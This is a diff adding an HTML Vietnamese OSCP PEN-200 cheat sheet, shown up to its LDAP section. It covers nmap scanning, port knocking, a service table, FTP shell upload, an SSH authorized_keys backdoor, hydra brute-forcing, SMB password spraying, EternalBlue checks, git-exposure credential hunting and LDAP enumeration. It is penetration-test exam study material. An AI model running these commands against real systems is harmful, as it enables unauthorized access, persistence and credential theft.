@@ -1,0 +1,2164 @@
+<!DOCTYPE html>
+<html lang="vi">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>OSCP PEN-200 Cheat Sheet</title>
+<style>
+:root{--bg:#1a1a2e;--bg2:#16213e;--bg3:#0f3460;--text:#e0e0e0;--text2:#a0aec0;--accent:#e94560;--code-bg:#0d1117;--code-text:#c9d1d9;--border:#30363d;--green:#3fb950;--yellow:#d29922;--blue:#58a6ff;--purple:#bc8cff;--orange:#ffa657;--red:#f85149;--sw:280px}
+.light{--bg:#f8f9fa;--bg2:#fff;--bg3:#e9ecef;--text:#212529;--text2:#6c757d;--accent:#c0392b;--code-bg:#f6f8fa;--code-text:#24292f;--border:#d0d7de;--green:#1a7f37;--yellow:#9a6700;--blue:#0969da;--purple:#8250df;--orange:#bc4c00;--red:#cf222e}
+*{margin:0;padding:0;box-sizing:border-box}
+body{font-family:'Segoe UI',system-ui,sans-serif;background:var(--bg);color:var(--text);line-height:1.6}
+#tb{position:fixed;top:0;left:0;right:0;height:54px;background:var(--bg2);border-bottom:1px solid var(--border);display:flex;align-items:center;gap:10px;padding:0 14px;z-index:1000}
+#tb h1{font-size:15px;color:var(--accent);white-space:nowrap;flex-shrink:0}
+#sw{flex:1;max-width:460px;position:relative}
+#si{width:100%;padding:7px 10px 7px 32px;background:var(--bg3);border:1px solid var(--border);border-radius:6px;color:var(--text);font-size:13px;outline:none}
+#si:focus{border-color:var(--accent)}
+#sico{position:absolute;left:9px;top:50%;transform:translateY(-50%);opacity:.5;font-size:13px}
+#sc{font-size:12px;color:var(--text2);white-space:nowrap}
+.btn{padding:5px 10px;border-radius:6px;border:1px solid var(--border);background:var(--bg3);color:var(--text);cursor:pointer;font-size:12px;white-space:nowrap}
+.btn:hover{background:var(--border)}
+#nav{position:fixed;top:54px;left:0;bottom:0;width:var(--sw);background:var(--bg2);border-right:1px solid var(--border);overflow-y:auto;padding:8px 0;z-index:900;scrollbar-width:thin}
+.ts{font-size:10px;font-weight:700;color:var(--text2);text-transform:uppercase;letter-spacing:1px;padding:10px 14px 3px}
+.tl{display:block;padding:5px 14px;font-size:12.5px;color:var(--text2);text-decoration:none;cursor:pointer;border-left:2px solid transparent;transition:all .12s}
+.tl:hover{color:var(--text);background:var(--bg3);border-left-color:var(--accent)}
+.tl.active{color:var(--accent);background:var(--bg3);border-left-color:var(--accent);font-weight:600}
+#main{margin-left:var(--sw);padding:68px 28px 60px;max-width:1080px}
+.sec{margin-bottom:20px;border-radius:10px;border:1px solid var(--border);overflow:hidden}
+.sh{display:flex;align-items:center;gap:9px;padding:13px 16px;background:var(--bg2);cursor:pointer;user-select:none}
+.sh:hover{background:var(--bg3)}
+.sh h2{font-size:16px;flex:1}
+.si2{font-size:19px}
+.ti{font-size:11px;color:var(--text2);transition:transform .2s}
+.sec.col .ti{transform:rotate(-90deg)}
+.sb{padding:16px;background:var(--bg)}
+.sec.col .sb{display:none}
+.sub{margin-bottom:16px}
+.stt{font-size:13px;font-weight:700;color:var(--blue);margin-bottom:7px;display:flex;align-items:center;gap:5px}
+.stt::before{content:'▸';color:var(--accent)}
+.ib{background:var(--bg2);border-left:3px solid var(--blue);padding:9px 13px;border-radius:0 6px 6px 0;margin-bottom:9px;font-size:13px;color:var(--text2)}
+pre{background:var(--code-bg);border:1px solid var(--border);border-radius:7px;padding:13px 14px;overflow-x:auto;margin:9px 0;position:relative}
+code{font-family:'Cascadia Code','Fira Code',Consolas,monospace;font-size:12.5px;color:var(--code-text)}
+.cp{position:absolute;top:7px;right:7px;background:var(--bg3);border:1px solid var(--border);color:var(--text2);padding:2px 7px;border-radius:4px;cursor:pointer;font-size:11px;opacity:0;transition:opacity .15s}
+pre:hover .cp{opacity:1}
+.cp:hover{background:var(--accent);color:#fff;border-color:var(--accent)}
+.cp.ok{background:var(--green);color:#fff;border-color:var(--green)}
+.c-c{color:#8b949e;font-style:italic}.c-g{color:var(--green)}.c-b{color:var(--blue)}.c-o{color:var(--orange)}.c-y{color:var(--yellow)}.c-p{color:var(--purple)}
+.tw{overflow-x:auto;margin:9px 0}
+table{width:100%;border-collapse:collapse;font-size:12.5px}
+th{background:var(--bg3);color:var(--text);padding:8px 11px;text-align:left;border-bottom:2px solid var(--border)}
+td{padding:6px 11px;border-bottom:1px solid var(--border);vertical-align:top}
+tr:hover td{background:var(--bg2)}
+td:first-child{font-weight:600;color:var(--blue);white-space:nowrap}
+td:nth-child(2){color:var(--green)}
+.hl{background:rgba(233,69,96,.35);border-radius:2px;padding:0 2px}
+.bdg{display:inline-block;padding:2px 7px;border-radius:10px;font-size:10px;font-weight:600;margin-left:6px}
+.br{background:rgba(248,81,73,.2);color:var(--red);border:1px solid rgba(248,81,73,.4)}
+.bg{background:rgba(63,185,80,.2);color:var(--green);border:1px solid rgba(63,185,80,.4)}
+.bb{background:rgba(88,166,255,.2);color:var(--blue);border:1px solid rgba(88,166,255,.4)}
+.topo{background:var(--code-bg);border:1px solid var(--border);border-radius:7px;padding:14px;font-family:monospace;font-size:12.5px;color:var(--green);line-height:1.8;overflow-x:auto}
+.cl{list-style:none}
+.cl li{padding:4px 0 4px 22px;position:relative;font-size:13px}
+.cl li::before{content:'☐';position:absolute;left:0;color:var(--accent)}
+.al{padding:9px 13px;border-radius:6px;margin:7px 0;font-size:13px}
+.aw{background:rgba(210,153,34,.15);border-left:3px solid var(--yellow);color:var(--yellow)}
+.ad{background:rgba(248,81,73,.15);border-left:3px solid var(--red);color:var(--red)}
+.ai{background:rgba(88,166,255,.15);border-left:3px solid var(--blue);color:var(--blue)}
+.ao{background:rgba(63,185,80,.15);border-left:3px solid var(--green);color:var(--green)}
+#nr{display:none;padding:50px;text-align:center;color:var(--text2)}
+#bt{position:fixed;bottom:22px;right:22px;width:38px;height:38px;background:var(--accent);color:#fff;border:none;border-radius:50%;cursor:pointer;font-size:17px;opacity:0;transition:opacity .3s;z-index:999}
+#bt.show{opacity:1}
+@media(max-width:768px){:root{--sw:0px}#nav{transform:translateX(-280px);transition:transform .3s;width:280px}#nav.open{transform:translateX(0)}#main{margin-left:0;padding:68px 14px 60px}#mb{display:block!important}}
+#mb{display:none}
+</style>
+</head>
+<body>
+<div id="tb">
+  <button class="btn" id="mb" onclick="toggleNav()">☰</button>
+  <h1>🔐 OSCP PEN-200 Cheat Sheet</h1>
+  <div id="sw"><span id="sico">🔍</span><input id="si" type="text" placeholder="Tìm kiếm... (Ctrl+K)" autocomplete="off"></div>
+  <span id="sc"></span>
+  <button class="btn" onclick="expandAll()">Mở hết</button>
+  <button class="btn" onclick="collapseAll()">Thu gọn</button>
+  <button class="btn" id="thb" onclick="toggleTheme()">🌙</button>
+</div>
+
+<nav id="nav">
+  <div class="ts">Chiến lược</div>
+  <a class="tl" onclick="go('s0')">🗺️ Topology &amp; Chiến lược</a>
+  <a class="tl" onclick="go('s1')">🔍 Host Discovery</a>
+  <div class="ts">Ports &amp; Services</div>
+  <a class="tl" onclick="go('s2')">🗂️ Bảng Port Nhanh</a>
+  <a class="tl" onclick="go('s3')">21 FTP / 22 SSH</a>
+  <a class="tl" onclick="go('s4')">25 SMTP / 53 DNS</a>
+  <a class="tl" onclick="go('s5')">80/443 HTTP/HTTPS</a>
+  <a class="tl" onclick="go('s6')">139/445 SMB / 389 LDAP</a>
+  <a class="tl" onclick="go('s7')">Databases (MSSQL/MySQL/PgSQL/Redis)</a>
+  <a class="tl" onclick="go('s8')">NFS/RDP/WinRM/Tomcat</a>
+  <a class="tl" onclick="go('s9')">rsync/VNC/IPMI/Oracle/SNMP/Docker</a>
+  <div class="ts">Web Attacks</div>
+  <a class="tl" onclick="go('s10')">💉 SQLi / LFI / Upload / CMDi</a>
+  <a class="tl" onclick="go('s27')">🔐 JWT / Git Exposure</a>
+  <a class="tl" onclick="go('s11')">🧪 SSTI / XXE / SSRF</a>
+  <div class="ts">Privilege Escalation</div>
+  <a class="tl" onclick="go('s12')">🐧 Linux PrivEsc</a>
+  <a class="tl" onclick="go('s13')">🪟 Windows PrivEsc</a>
+  <a class="tl" onclick="go('s14')">💻 DLL Hijacking</a>
+  <div class="ts">Active Directory</div>
+  <a class="tl" onclick="go('s15')">📡 Responder + NTLM Relay</a>
+  <a class="tl" onclick="go('s16')">🏰 Active Directory</a>
+  <a class="tl" onclick="go('s17')">📜 AD CS / Certipy / LAPS</a>
+  <div class="ts">Post-Exploit</div>
+  <a class="tl" onclick="go('s18')">🔑 Dump Credentials &amp; Spray</a>
+  <a class="tl" onclick="go('s25')">🗝️ KeePass/DevOps/File Crack</a>
+  <a class="tl" onclick="go('s30')">🔍 Credentials Hunting</a>
+  <a class="tl" onclick="go('s31')">🐍 Python Port Scanner (Tunnel)</a>
+  <a class="tl" onclick="go('s28')">🔧 Kill / Recovery</a>
+  <a class="tl" onclick="go('s29')">🃏 Tricks &amp; Quick Wins</a>
+  <a class="tl" onclick="go('s19')">🔀 Pivoting (Chisel/SSH/Ligolo)</a>
+  <a class="tl" onclick="go('s20')">📂 File Transfer</a>
+  <a class="tl" onclick="go('s21')">🌐 Reverse Shell</a>
+  <a class="tl" onclick="go('s22')">🔐 Password Cracking</a>
+  <div class="ts">Exam</div>
+  <a class="tl" onclick="go('s23')">📋 Checklist</a>
+  <a class="tl" onclick="go('s24')">⚡ Notes Thi</a>
+</nav>
+
+<main id="main">
+<div id="nr">🔍 Không tìm thấy: "<span id="qt"></span>"</div>
+
+<!-- NOTION RESOURCES -->
+<div style="display:flex;gap:10px;flex-wrap:wrap;margin:0 0 14px 0">
+<a href="https://app.notion.com/p/OSCP-2026-Resource-38ffc7553bcc801f8c3cd93231135ebc" target="_blank" style="display:inline-flex;align-items:center;gap:6px;padding:7px 13px;background:#1e1e2e;border:1px solid #374151;border-radius:8px;color:#a5b4fc;font-size:12.5px;text-decoration:none;font-weight:500">📚 OSCP 2026 Resource</a>
+<a href="https://app.notion.com/p/Flow-2026-OSCP-3aefc7553bcc80b2b828d6b5d6edfd1b" target="_blank" style="display:inline-flex;align-items:center;gap:6px;padding:7px 13px;background:#1e1e2e;border:1px solid #374151;border-radius:8px;color:#a5b4fc;font-size:12.5px;text-decoration:none;font-weight:500">🔀 Flow 2026 OSCP</a>
+<a href="https://app.notion.com/p/PEN-200-IPMAC-2026-351fc7553bcc802dbf7fd6f62274ee99" target="_blank" style="display:inline-flex;align-items:center;gap:6px;padding:7px 13px;background:#1e1e2e;border:1px solid #374151;border-radius:8px;color:#6ee7b7;font-size:12.5px;text-decoration:none;font-weight:500">🔌 PEN-200 IP/MAC + Ligolo Setup</a>
+</div>
+
+<!-- S0: TOPOLOGY -->
+<!-- S1: DISCOVERY -->
+<div class="sec" id="s1">
+<div class="sh" onclick="tog(this)"><span class="si2">🔍</span><h2>HOST DISCOVERY &amp; NMAP</h2><span class="ti">▼</span></div>
+<div class="sb">
+<div class="sub"><div class="stt">Flags Nmap quan trọng</div>
+<div class="tw"><table>
+<tr><th>Flag</th><th>Ý nghĩa</th></tr>
+<tr><td><code>-p-</code></td><td>Scan TẤT CẢ 65535 port (mặc định 1000)</td></tr>
+<tr><td><code>--min-rate 5000</code></td><td>5000 packet/giây — nhanh hơn, có thể miss trên mạng chậm</td></tr>
+<tr><td><code>-Pn</code></td><td>Bỏ qua ping check — dùng khi target block ICMP</td></tr>
+<tr><td><code>-sV</code></td><td>Detect <b>version</b> service → biết version → tra CVE chính xác</td></tr>
+<tr><td><code>-sC</code></td><td>Chạy default <b>scripts</b> → tự check: anonymous FTP, SMB info, SSL...</td></tr>
+<tr><td><code>-sT</code></td><td>TCP connect scan — dùng qua proxychains (SYN cần raw socket)</td></tr>
+<tr><td><code>-sS</code></td><td>SYN scan (mặc định, cần root) — nhanh, ít bị log hơn -sT</td></tr>
+<tr><td><code>-sU</code></td><td>UDP scan — DNS(53), SNMP(161), NFS(2049)</td></tr>
+<tr><td><code>-oN</code></td><td>Output Normal (đọc được) — dùng để extract ports</td></tr>
+<tr><td><code>--open</code></td><td>Chỉ hiện port đang mở, bỏ filtered/closed</td></tr>
+</table></div></div>
+<pre><code><span class="c-c"># Ping sweep</span>
+for i in $(seq 1 254); do (ping -c1 -W1 172.16.50.$i &gt;/dev/null &amp;&amp; echo "UP: 172.16.50.$i") &amp;; done; wait
+fping -a -g 192.168.100.0/24 2&gt;/dev/null
+nmap -sn 192.168.100.0/24 -oG - | grep "Up" | awk '{print $2}'
+proxychains nmap -sT -Pn --open -p 22,80,443,445,3389 192.168.1.0/24  <span class="c-c"># [KALI] qua pivot</span>
+
+<span class="c-c"># ═══ BƯỚC 1: Scan nhanh TẤT CẢ port ═══ [KALI]</span>
+nmap -p- --min-rate 5000 -Pn <span class="c-o">IP</span> -oN ports.txt
+
+<span class="c-c"># ═══ BƯỚC 2: Scan chi tiết port tìm được ═══ [KALI]</span>
+ports=$(grep "^[0-9]" ports.txt | cut -d'/' -f1 | tr '\n' ',')
+nmap -sV -sC -p $ports <span class="c-o">IP</span> -oN detail.txt
+
+<span class="c-c"># ═══ BƯỚC 3: Plan attack theo port ═══</span>
+<span class="c-c"># 21=FTP anonymous  | 22=SSH creds  | 80/443=web enum</span>
+<span class="c-c"># 445=SMB shares    | 389=LDAP users | 3306=MySQL sa</span>
+<span class="c-c"># Port lạ → nc IP PORT (banner grab)</span>
+
+nmap -sU --top-ports 20 <span class="c-o">IP</span>  <span class="c-c"># UDP: SNMP(161), IPMI(623), NFS(2049)</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">Port Knocking — mở port ẩn</div>
+<div class="al" style="background:#1a1a2e;border-color:#7c3aed;color:#c4b5fd;margin-bottom:8px">
+<strong>Port Knocking là gì?</strong> Firewall ẩn service (ví dụ SSH port 22) — chỉ mở sau khi gửi SYN đến đúng port theo đúng thứ tự. Dấu hiệu: SSH không thấy trên nmap dù có hint file <code>/etc/knockd.conf</code> hoặc source code đề cập.
+</div>
+<pre><code><span class="c-c"># Bước 1: Tìm sequence — thường trong /etc/knockd.conf hoặc source code</span>
+cat /etc/knockd.conf
+<span class="c-c"># sequence = 7000,8000,9000  ← đây là thứ tự cần knock</span>
+<span class="c-c"># seq_timeout = 5             ← phải knock xong trong 5 giây!</span>
+
+<span class="c-c"># Bước 2a: Dùng tool knock (lý tưởng nhất)</span>
+knock <span class="c-o">192.168.111.3</span> 7000 8000 9000
+<span class="c-c"># hoặc chỉ định protocol:</span>
+knock <span class="c-o">192.168.111.3</span> 7000:tcp 8000:tcp 9000:tcp
+
+<span class="c-c"># Bước 2b: Dùng nmap nếu không có tool knock</span>
+nmap -Pn --max-retries 0 -p 7000 <span class="c-o">192.168.111.3</span>
+nmap -Pn --max-retries 0 -p 8000 <span class="c-o">192.168.111.3</span>
+nmap -Pn --max-retries 0 -p 9000 <span class="c-o">192.168.111.3</span>
+<span class="c-c"># --max-retries 0 = chỉ gửi 1 SYN, không chờ reply → đúng như knock</span>
+
+<span class="c-c"># Bước 2c: Dùng bash + nc nếu không có cả 2</span>
+for p in 7000 8000 9000; do nc -z -w1 <span class="c-o">192.168.111.3</span> $p; done
+
+<span class="c-c"># Bước 3: Verify port đã mở</span>
+nmap -Pn -p 22 <span class="c-o">192.168.111.3</span>
+<span class="c-c"># → 22/tcp open ssh  ← thành công!</span>
+
+<span class="c-c"># Nếu không biết sequence → thử tìm trong:</span>
+<span class="c-c"># /etc/knockd.conf   /etc/knock.conf   /usr/local/etc/knockd.conf</span>
+<span class="c-c"># source code (config.php, settings.py, .env, Dockerfile...)</span>
+<span class="c-c"># git history: git log -p --all | grep -i "knock\|sequence\|7000"</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div></div>
+
+<!-- S2: PORT TABLE -->
+<div class="sec" id="s2">
+<div class="sh" onclick="tog(this)"><span class="si2">🗂️</span><h2>BẢNG PORT NHANH</h2><span class="ti">▼</span></div>
+<div class="sb"><div class="tw"><table>
+<tr><th>Port</th><th>Service</th><th>Tool đầu tiên</th><th>Dấu hiệu nguy hiểm</th></tr>
+<tr><td>21</td><td>FTP</td><td>ftp IP → anonymous</td><td>Write to webroot</td></tr>
+<tr><td>22</td><td>SSH</td><td>ssh -i key user@IP</td><td>Reuse creds, old version</td></tr>
+<tr><td>25</td><td>SMTP</td><td>nc IP 25 + VRFY</td><td>Open relay, user enum</td></tr>
+<tr><td>53</td><td>DNS</td><td>dig axfr @IP domain</td><td>Zone transfer thành công</td></tr>
+<tr><td>80/443</td><td>HTTP</td><td>gobuster + whatweb</td><td>Upload, LFI, SQLi, SSTI, XXE</td></tr>
+<tr><td>110</td><td>POP3</td><td>telnet IP 110</td><td>Email có creds</td></tr>
+<tr><td>139/445</td><td>SMB</td><td>smbclient -L //IP -N</td><td>Write share, no-auth, MS17-010</td></tr>
+<tr><td>389</td><td>LDAP</td><td>ldapsearch -x</td><td>Anonymous bind, description có pass</td></tr>
+<tr><td>873</td><td>rsync</td><td>rsync rsync://IP/</td><td>No-auth = dump files</td></tr>
+<tr><td>1433</td><td>MSSQL</td><td>impacket-mssqlclient</td><td>xp_cmdshell, sa blank pass</td></tr>
+<tr><td>1521</td><td>Oracle</td><td>odat sidguesser</td><td>DBA role = OS command</td></tr>
+<tr><td>2049</td><td>NFS</td><td>showmount -e IP</td><td>no_root_squash</td></tr>
+<tr><td>2375</td><td>Docker API</td><td>curl http://IP:2375</td><td>Exposed = host root</td></tr>
+<tr><td>3306</td><td>MySQL</td><td>mysql -h IP -u root</td><td>No pass, INTO OUTFILE</td></tr>
+<tr><td>3389</td><td>RDP</td><td>xfreerdp /pth:HASH</td><td>Pass-the-Hash</td></tr>
+<tr><td>5432</td><td>PostgreSQL</td><td>psql -h IP -U postgres</td><td>COPY FROM PROGRAM = RCE</td></tr>
+<tr><td>5900</td><td>VNC</td><td>vncviewer IP</td><td>Default/weak password</td></tr>
+<tr><td>5985</td><td>WinRM</td><td>evil-winrm -i IP</td><td>Admin hash = full shell</td></tr>
+<tr><td>6379</td><td>Redis</td><td>redis-cli -h IP ping</td><td>No-auth + chạy root</td></tr>
+<tr><td>8080</td><td>Tomcat</td><td>Manager /manager/html</td><td>Default creds → WAR deploy</td></tr>
+<tr><td>8888</td><td>Jupyter</td><td>curl http://IP:8888</td><td>No-auth = RCE</td></tr>
+<tr><td>9200</td><td>Elasticsearch</td><td>curl http://IP:9200</td><td>No-auth = dump all</td></tr>
+<tr><td>27017</td><td>MongoDB</td><td>mongosh IP</td><td>No-auth = dump all</td></tr>
+<tr><td>161/udp</td><td>SNMP</td><td>onesixtyone IP</td><td>Community=public</td></tr>
+<tr><td>623/udp</td><td>IPMI</td><td>Metasploit dumphashes</td><td>Hash dump no-auth</td></tr>
+</table></div></div></div>
+
+<!-- S3: FTP / SSH -->
+<div class="sec" id="s3">
+<div class="sh" onclick="tog(this)"><span class="si2">📁</span><h2>Port 21 — FTP &amp; Port 22 — SSH</h2><span class="ti">▼</span></div>
+<div class="sb">
+<div class="sub"><div class="stt">FTP — Workflow + Example Output [KALI]</div>
+<pre><code><span class="c-c"># BƯỚC 1: Anonymous login</span>
+ftp <span class="c-o">IP</span>
+<span class="c-c"># Name: anonymous | Password: (Enter)</span>
+<span class="c-c"># 230 Login successful. ← THÀNH CÔNG!</span>
+
+<span class="c-c"># BƯỚC 2: Liệt kê file (kể cả file ẩn)</span>
+ftp> ls -la
+<span class="c-c"># drwxrwxrwx  uploads/        ← WRITE = upload shell!</span>
+<span class="c-c"># -rw-r--r--  note.txt        ← đọc ngay!</span>
+<span class="c-c"># -rw-r--r--  backup.zip      ← tải về!</span>
+
+<span class="c-c"># BƯỚC 3: Tải file + đọc</span>
+ftp> binary   <span class="c-c"># BẮT BUỘC trước khi tải exe/php</span>
+ftp> get note.txt
+<span class="c-c"># → cat note.txt → "Password: Admin@2024!" → thử SSH/web login!</span>
+
+<span class="c-c"># BƯỚC 4: Upload shell nếu FTP map vào webroot</span>
+ftp> cd uploads
+ftp> put shell.php   <span class="c-c"># → http://IP/uploads/shell.php → RCE!</span>
+
+wget -m ftp://anonymous:anonymous@<span class="c-o">IP</span>  <span class="c-c"># tải toàn bộ về</span>
+hydra -L users.txt -P rockyou.txt <span class="c-o">IP</span> ftp -t 4
+searchsploit vsftpd 2.3.4  <span class="c-c"># backdoor → port 6200</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">SSH</div>
+<pre><code>ssh user@<span class="c-o">IP</span>
+chmod 600 id_rsa && ssh -i id_rsa user@<span class="c-o">IP</span>
+
+ssh -L 8080:127.0.0.1:8080 user@<span class="c-o">IP</span>  <span class="c-c"># Local forward</span>
+ssh -D 1080 user@<span class="c-o">IP</span>                  <span class="c-c"># SOCKS5 proxy</span>
+
+<span class="c-c"># Backdoor: thêm SSH key → SSH không cần password</span>
+mkdir -p ~/.ssh && chmod 700 ~/.ssh
+echo "ssh-rsa AAAA..." >> ~/.ssh/authorized_keys
+chmod 600 ~/.ssh/authorized_keys</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div></div></div>
+
+<!-- S4: SMTP / DNS -->
+<div class="sec" id="s4">
+<div class="sh" onclick="tog(this)"><span class="si2">📧</span><h2>Port 25 — SMTP &amp; Port 53 — DNS</h2><span class="ti">▼</span></div>
+<div class="sb">
+<div class="sub"><div class="stt">SMTP — User Enumeration</div>
+<pre><code>nc <span class="c-o">IP</span> 25
+EHLO test
+VRFY root          <span class="c-c"># 252=tồn tại, 550=không</span>
+EXPN admins        <span class="c-c"># leak danh sách nhóm</span>
+
+smtp-user-enum -M VRFY -U /usr/share/seclists/Usernames/top-usernames-shortlist.txt -t <span class="c-o">IP</span>
+swaks --to victim@domain --from attacker@domain --server <span class="c-o">IP</span>  <span class="c-c"># test open relay</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">DNS — Zone Transfer + Next Steps [KALI]</div>
+<pre><code>dig axfr @<span class="c-o">IP</span> domain.local
+<span class="c-c"># corp.local.      A    192.168.1.10   ← DC</span>
+<span class="c-c"># web.corp.local.  A    192.168.1.20   ← web server!</span>
+<span class="c-c"># dev.corp.local.  A    192.168.1.30   ← dev!</span>
+<span class="c-c"># db.corp.local.   A    192.168.1.40   ← database!</span>
+<span class="c-c"># THÀNH CÔNG → biết toàn bộ topology!</span>
+
+<span class="c-c"># TIẾP THEO: thêm tất cả vào /etc/hosts rồi scan tiếp</span>
+echo "192.168.1.10 dc01.corp.local corp.local" &gt;&gt; /etc/hosts
+echo "192.168.1.20 web.corp.local" &gt;&gt; /etc/hosts
+<span class="c-c"># Rồi: nmap scan từng IP mới, http://web.corp.local</span>
+
+gobuster dns -d domain.local \
+  -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -r <span class="c-o">IP</span>
+<span class="c-c"># Found: dev.corp.local ← subdomain ẩn!</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div></div></div>
+
+<!-- S5: HTTP -->
+<div class="sec" id="s5">
+<div class="sh" onclick="tog(this)"><span class="si2">🌐</span><h2>Port 80/443 — HTTP/HTTPS</h2><span class="ti">▼</span></div>
+<div class="sb">
+<div class="sub"><div class="stt">Fingerprint [KALI]</div>
+<pre><code>whatweb http://<span class="c-o">IP</span>
+<span class="c-c"># Apache[2.4.49], PHP[7.4.21], WordPress[5.8.1] → tra exploit!</span>
+curl -sI http://<span class="c-o">IP</span>
+<span class="c-c"># Server: Apache/2.4.49 → CVE-2021-41773!</span>
+<span class="c-c"># X-Powered-By: PHP/7.4.21</span>
+curl http://<span class="c-o">IP</span>/robots.txt
+<span class="c-c"># Disallow: /admin/ ← VÀO NGAY!</span>
+<span class="c-c"># Disallow: /backup/ ← TẢI VỀ!</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">Directory Bruteforce + Next Steps [KALI]</div>
+<pre><code>gobuster dir -u http://<span class="c-o">IP</span> \
+  -w /usr/share/seclists/Discovery/Web-Content/raft-small-directories.txt \
+  -x php,html,txt,bak,old,zip -t 40
+<span class="c-c"># /admin         (301) → /admin/  ← thử creds!</span>
+<span class="c-c"># /login.php     (200) ← SQL injection?</span>
+<span class="c-c"># /config.php.bak (200) ← TẢI VỀ NGAY!</span>
+<span class="c-c"># /uploads       (200) ← xem file, thử upload shell</span>
+
+<span class="c-c"># TIẾP THEO khi thấy .bak:</span>
+curl http://<span class="c-o">IP</span>/config.php.bak
+<span class="c-c"># define('DB_PASSWORD', 'db_pass_2024!'); ← DATABASE CREDS!</span>
+
+ffuf -u http://<span class="c-o">IP</span>/FUZZ -w /usr/share/seclists/Discovery/Web-Content/common.txt -ac -e .php,.bak,.zip -t 40</code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">VHOST Enum [KALI]</div>
+<pre><code>curl -s http://<span class="c-o">IP</span>/ | wc -c   <span class="c-c"># đo size mặc định, ví dụ: 1024</span>
+ffuf -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt \
+  -u http://<span class="c-o">IP</span> -H "Host: FUZZ.target.htb" -fs 1024
+<span class="c-c"># dev    [200, Size: 4521] ← TÌM THẤY VHOST!</span>
+<span class="c-c"># admin  [302, Size: 0]   ← redirect đến login!</span>
+echo "<span class="c-o">IP</span> dev.target.htb admin.target.htb" &gt;&gt; /etc/hosts
+<span class="c-c"># Rồi gobuster dir http://dev.target.htb lại từ đầu!</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">Git Exposure → Source Code [KALI]</div>
+<pre><code>curl -s http://<span class="c-o">IP</span>/.git/HEAD
+<span class="c-c"># ref: refs/heads/main ← CÓ! → dump được</span>
+git-dumper http://<span class="c-o">IP</span>/.git/ /tmp/git_dump/
+
+cd /tmp/git_dump/
+git log --oneline
+<span class="c-c"># a3f9b2c Remove hardcoded credentials ← ĐÁNG NGHI!</span>
+<span class="c-c"># b1c4d8e Add database connection</span>
+
+git show a3f9b2c
+<span class="c-c"># -DB_PASSWORD=SuperSecret2024!  ← TÌM THẤY TRONG DIFF!</span>
+
+grep -ri "password" /tmp/git_dump/ | grep -v ".git"
+<span class="c-c"># config/db.php: $password = "dbpass123!"; ← CREDS!</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div></div></div>
+
+<!-- S6: SMB / LDAP -->
+<div class="sec" id="s6">
+<div class="sh" onclick="tog(this)"><span class="si2">🗄️</span><h2>Port 139/445 — SMB &amp; Port 389 — LDAP</h2><span class="ti">▼</span></div>
+<div class="sb">
+<div class="sub"><div class="stt">SMB — Workflow từng bước [KALI]</div>
+<pre><code><span class="c-c"># BƯỚC 1: List shares (không cần creds)</span>
+smbclient -L //<span class="c-o">IP</span> -N
+<span class="c-c"># Output: SHARE type → tìm Disk share không phải ADMIN$/C$/IPC$</span>
+
+<span class="c-c"># BƯỚC 2: Check permission từng share</span>
+smbmap -H <span class="c-o">IP</span>
+<span class="c-c"># READ ONLY | READ,WRITE ← WRITE = upload shell nếu map vào webroot!</span>
+
+<span class="c-c"># BƯỚC 3: Vào share và tải file</span>
+smbclient //<span class="c-o">IP</span>/public -N    <span class="c-c"># anonymous</span>
+smb: \&gt; recurse ON            <span class="c-c"># vào tất cả subfolder</span>
+smb: \&gt; prompt OFF            <span class="c-c"># không hỏi confirm</span>
+smb: \&gt; mget *                <span class="c-c"># tải hết → tìm creds/config</span>
+<span class="c-c"># Lệnh hữu ích trong smb: ls / cd dir / get file / put file</span>
+
+<span class="c-c"># BƯỚC 4: Enum users/groups</span>
+netexec smb <span class="c-o">IP</span> --users --groups --pass-pol
+enum4linux -a <span class="c-o">IP</span>
+
+<span class="c-c"># BƯỚC 5: EternalBlue MS17-010</span>
+nmap --script smb-vuln-ms17-010 -p 445 <span class="c-o">IP</span>
+<span class="c-c"># VULNERABLE → use exploit/windows/smb/ms17_010_eternalblue → SYSTEM!</span>
+
+<span class="c-c"># BƯỚC 6: Spray creds sau khi dump</span>
+netexec smb 192.168.1.0/24 -u Administrator -p Password123 --continue-on-success
+netexec smb 192.168.1.0/24 -u Administrator -H NTLM_HASH --continue-on-success
+<span class="c-c"># [+] = thành công | (Pwn3d!) = admin!</span></code><button class="cp" onclick="cp(this)">copy</button></pre>
+</div>
+<div class="sub"><div class="stt">LDAP — Tìm Password trong Description! [KALI]</div>
+<div class="tw"><table>
+<tr><th>Flag</th><th>Ý nghĩa</th></tr>
+<tr><td><code>-x</code></td><td>Simple authentication (không dùng SASL)</td></tr>
+<tr><td><code>-H ldap://IP</code></td><td>URL server. Dùng <code>ldaps://</code> cho port 636 (SSL)</td></tr>
+<tr><td><code>-b "dc=corp,dc=local"</code></td><td>Base DN — search từ đây. <code>corp.local</code> → <code>dc=corp,dc=local</code></td></tr>
+<tr><td><code>-D "user@corp.local"</code></td><td>User để authenticate</td></tr>
+<tr><td><code>-w "password"</code></td><td>Password</td></tr>
+<tr><td><code>(description=*)</code></td><td>Filter — user nào có description field</td></tr>
+</table></div>
+<pre><code><span class="c-c"># Test anonymous bind</span>
+ldapsearch -x -H ldap://<span class="c-o">IP</span> -b "dc=corp,dc=local"
+<span class="c-c"># Có data = anonymous bind ON → đọc không cần creds!</span>
+
+<span class="c-c"># Lấy danh sách users</span>
+ldapsearch -x -H ldap://<span class="c-o">IP</span> -b "dc=corp,dc=local" \
+  -D "user@corp.local" -w "password" "(objectClass=user)" cn sAMAccountName description
+
+<span class="c-c"># ⚡ TÌM PASSWORD TRONG FIELD DESCRIPTION!</span>
+ldapsearch -x -H ldap://<span class="c-o">IP</span> -b "dc=corp,dc=local" \
+  -D "user@corp.local" -w "password" "(description=*)" description sAMAccountName
